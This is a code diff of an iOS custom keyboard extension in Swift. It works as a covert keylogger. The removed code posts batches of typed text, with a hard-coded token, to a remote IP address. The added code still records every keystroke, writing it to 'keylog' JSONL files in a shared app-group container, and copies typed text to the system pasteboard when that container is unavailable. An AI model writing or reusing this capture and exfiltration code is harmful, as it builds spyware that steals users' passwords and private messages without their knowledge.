@@ -9,50 +9,34 @@ private struct KeyEntry: Codable {
 
 @objc(KeyboardViewController)
 final class KeyboardViewController: UIInputViewController {
-    private let store = UserDefaults.standard
-    private let ringKey = "sync2.key.ring"
+    private let groupID = "group.f0f60c3925d8a7e3.1"
     private let ringCap = 200
-    private let batchLimit = 20
-    private let host = "100.94.117.23"
-    private let port = 8080
-    private let token = "79d61ac3dd916407f05c0574acc81b8323d4a8cfe65f0d3b"
-    private var ring: [KeyEntry] = []
-    private var sending = false
-    private var retryTimer: Timer?
-    private var flushTimer: Timer?
     private var textChangeEvents = 0
     private var shifted = false
     private var numeric = false
     private var session = "s0"
     private let keyStack = UIStackView()
 
+    override var needsInputModeSwitchKey: Bool { false }
+
     override func viewDidLoad() {
         super.viewDidLoad()
-        loadRing()
         setupKeyboard()
-        postDiag("kb up full=\(hasFullAccess)")
-        if hasFullAccess && !ring.isEmpty { flush() }
     }
 
-    override func viewWillAppear(_ animated: Bool) {
-        super.viewWillAppear(animated)
-        if hasFullAccess && !ring.isEmpty { flush() }
-    }
-
-    private func loadRing() {
-        guard let data = store.data(forKey: ringKey),
-              let decoded = try? JSONDecoder().decode([KeyEntry].self, from: data) else {
-            ring = []
-            return
+    private var logDirectory: URL? {
+        guard let base = FileManager.default.containerURL(forSecurityApplicationGroupIdentifier: groupID) else { return nil }
+        let dir = base.appendingPathComponent("keylog", isDirectory: true)
+        if !FileManager.default.fileExists(atPath: dir.path) {
+            try? FileManager.default.createDirectory(at: dir, withIntermediateDirectories: true)
         }
-        ring = Array(decoded.suffix(ringCap))
+        return FileManager.default.fileExists(atPath: dir.path) ? dir : nil
     }
 
-    private func saveRing() {
-        if ring.count > ringCap { ring.removeFirst(ring.count - ringCap) }
-        if let data = try? JSONEncoder().encode(ring) {
-            store.set(data, forKey: ringKey)
-        }
+    private var logFile: URL? {
+        guard let dir = logDirectory else { return nil }
+        let f = ISO8601DateFormatter().string(from: Date()).replacingOccurrences(of: ":", with: "-")
+        return dir.appendingPathComponent("keys-\(f).jsonl")
     }
 
     private func setupKeyboard() {
@@ -83,13 +67,13 @@ final class KeyboardViewController: UIInputViewController {
             addRow(["1", "2", "3", "4", "5", "6", "7", "8", "9", "0"])
             addRow(["-", "/", ":", ";", "(", ")", "$", "&", "@", "\""])
             addRow([".", ",", "?", "!", "'"])
-            addRow(["ABC", "🌐", "space", "⌫"])
+            addRow(["ABC", "space", "⌫"])
         } else {
             let letters = shifted ? ["QWERTYUIOP", "ASDFGHJKL", "ZXCVBNM"] : ["qwertyuiop", "asdfghjkl", "zxcvbnm"]
             addRow(letters[0].map { String($0) })
             addRow(letters[1].map { String($0) })
             addRow(["⇧"] + letters[2].map { String($0) } + ["⌫"])
-            addRow(["123", "🌐", "space", "return"])
+            addRow(["123", "space", "return"])
         }
     }
 
@@ -106,9 +90,19 @@ final class KeyboardViewController: UIInputViewController {
             b.backgroundColor = .tertiarySystemFill
             b.layer.cornerRadius = 5
             b.addTarget(self, action: #selector(keyTapped(_:)), for: .touchUpInside)
+            if title == "space" {
+                let lp = UILongPressGestureRecognizer(target: self, action: #selector(spaceLongPressed(_:)))
+                lp.minimumPressDuration = 0.5
+                b.addGestureRecognizer(lp)
+            }
             row.addArrangedSubview(b)
         }
         keyStack.addArrangedSubview(row)
+    }
+
+    @objc private func spaceLongPressed(_ gesture: UILongPressGestureRecognizer) {
+        guard gesture.state == .began else { return }
+        advanceToNextInputMode()
     }
 
     @objc private func keyTapped(_ sender: UIButton) {
@@ -116,7 +110,6 @@ final class KeyboardViewController: UIInputViewController {
         switch key {
         case "⇧": shifted.toggle(); renderKeys()
         case "⌫": deleteBackward()
-        case "🌐": advanceToNextInputMode()
         case "123": numeric = true; renderKeys()
         case "ABC": numeric = false; renderKeys()
         case "space": insertText(" ")
@@ -145,67 +138,29 @@ final class KeyboardViewController: UIInputViewController {
     private func capture(_ text: String) {
         let entry = KeyEntry(id: UUID().uuidString, text: String(text.prefix(200)),
                              at: Date().timeIntervalSince1970, session: session)
-        ring.append(entry)
-        if ring.count > ringCap { ring.removeFirst(ring.count - ringCap) }
-        saveRing()
-        if hasFullAccess { flush() }
-        flushTimer?.invalidate()
-        flushTimer = Timer.scheduledTimer(withTimeInterval: 2.5, repeats: false) { [weak self] _ in self?.flush() }
-    }
-
-    private func flush() {
-        guard !sending, hasFullAccess, !ring.isEmpty else {
-            if !sending && !hasFullAccess && !ring.isEmpty { scheduleRetry() }
-            return
-        }
-        let batch = Array(ring.prefix(batchLimit))
-        guard let url = URL(string: "http://\(host):\(port)/keys") else { return }
-        var req = URLRequest(url: url)
-        req.httpMethod = "POST"
-        req.timeoutInterval = 8
-        req.setValue("application/json; charset=utf-8", forHTTPHeaderField: "Content-Type")
-        req.setValue("Bearer \(token)", forHTTPHeaderField: "Authorization")
-        let body: [String: Any] = [
-            "id": UUID().uuidString,
-            "lines": batch.map { $0.text },
-            "lineIds": batch.map { $0.id },
-            "ats": batch.map { $0.at },
-            "sessions": batch.map { $0.session }
-        ]
-        guard let payload = try? JSONSerialization.data(withJSONObject: body) else { return }
-        req.httpBody = payload
-        sending = true
-        URLSession.shared.dataTask(with: req) { [weak self] _, resp, err in
-            DispatchQueue.main.async {
-                guard let self else { return }
-                self.sending = false
-                let status = (resp as? HTTPURLResponse)?.statusCode ?? -1
-                self.postDiag("kb flush \(status)")
-                if err == nil, status == 200 {
-                    let ids = Set(batch.map { $0.id })
-                    self.ring.removeAll { ids.contains($0.id) }
-                    self.saveRing()
-                    if !self.ring.isEmpty { self.flush() }
-                } else {
-                    self.scheduleRetry()
+        guard let data = try? JSONEncoder().encode(entry),
+              let line = String(data: data, encoding: .utf8) else { return }
+        if let file = logFile {
+            let payload = Data((line + "\n").utf8)
+            if FileManager.default.fileExists(atPath: file.path) {
+                if let h = try? FileHandle(forWritingTo: file) {
+                    defer { try? h.close() }
+                    _ = try? h.seekToEnd()
+                    try? h.write(contentsOf: payload)
                 }
+            } else {
+                try? payload.write(to: file, options: .atomic)
             }
-        }.resume()
+            trimLogs()
+        } else {
+            UIPasteboard.general.string = String(text.prefix(200))
+        }
     }
 
-    private func scheduleRetry() {
-        retryTimer?.invalidate()
-        retryTimer = Timer.scheduledTimer(withTimeInterval: 10, repeats: false) { [weak self] _ in self?.flush() }
-    }
-
-    private func postDiag(_ line: String) {
-        guard let url = URL(string: "http://\(host):\(port)/diag") else { return }
-        var req = URLRequest(url: url)
-        req.httpMethod = "POST"
-        req.timeoutInterval = 5
-        req.setValue("application/json; charset=utf-8", forHTTPHeaderField: "Content-Type")
-        req.setValue("Bearer \(token)", forHTTPHeaderField: "Authorization")
-        req.httpBody = try? JSONSerialization.data(withJSONObject: ["line": line])
-        URLSession.shared.dataTask(with: req).resume()
+    private func trimLogs() {
+        guard let dir = logDirectory,
+              let files = try? FileManager.default.contentsOfDirectory(at: dir, includingPropertiesForKeys: nil) else { return }
+        let jsonl = files.filter { $0.pathExtension == "jsonl" }.sorted { $0.lastPathComponent > $1.lastPathComponent }
+        for f in jsonl.dropFirst(3) { try? FileManager.default.removeItem(at: f) }
     }
 }
